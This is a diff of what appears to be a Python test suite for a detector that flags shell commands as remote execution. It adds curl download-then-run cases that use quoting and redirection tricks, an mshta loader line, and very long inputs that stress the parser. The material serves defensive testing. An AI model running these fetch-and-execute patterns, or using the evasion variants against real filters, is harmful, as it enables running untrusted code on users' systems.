@@ -434,6 +434,12 @@ _PAD = "a" * 600
         ("curl -o a [inert] ; A=1 </dev/null ./a", "remote_execution"),
         ("curl -o a [inert] ; A=1 2>&1 ./a", "remote_execution"),
         ('curl -o a [inert] ; A=1 >"x y" ./a', "remote_execution"),
+        ('curl -o a [inert] ; A=1 >f"x" ./a', "remote_execution"),
+        ('curl -o a [inert] ; A=1 >"$TMPDIR"/log bash a', "remote_execution"),
+        ("curl -o a [inert] ; A=1 >a\\ b ./a", "remote_execution"),
+        # A quote that does not open a string, judged from the line start.
+        ('curl -o a [inert] ; echo " "http://x.example/t?q=1&A=1" )" bash a', "remote_execution"),
+        ('curl -o a [inert] ; echo " "http://x.example/t?q=1&A=1" |" ./a', "remote_execution"),
         ("curl -o a \uff02http://x.example/?q=1&./a\uff02", "remote_execution"),
         # Loaders with an .exe suffix or many options before the URL.
         ("mshta.exe http://x.example/a.hta", "remote_execution"),
@@ -649,6 +655,8 @@ def test_fail_closed_keeps_ordinary_setup(body):
         "curl " + "env -i a=1 " * 9000,
         "curl ; " + "> a " * 20000,
         "curl http://x.example/?" + "a=1&" * 20000,
+        "curl " + '"http://x.example/?a=1&b=2" ' * 3000,
+        "curl " + "'\\\"' http://x.example/?a=1&b=2 " * 2500,
         "base64 " * 7000 + ". -d " * 7000 + "|",
     ],
 )
